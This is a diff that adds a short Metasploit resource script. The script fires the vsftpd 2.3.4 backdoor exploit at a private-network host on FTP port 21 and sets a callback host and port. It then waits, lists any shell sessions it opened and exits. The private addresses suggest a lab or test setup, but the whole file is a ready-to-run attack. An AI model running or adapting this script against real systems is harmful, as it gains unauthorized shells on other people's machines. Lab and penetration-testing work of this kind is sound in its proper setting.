@@ -1,0 +1,10 @@
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS 172.28.0.10
+set RPORT 21
+set LHOST 172.28.0.1
+set LPORT 4444
+set ExitOnSession false
+exploit -z
+sleep 25
+sessions -l
+exit
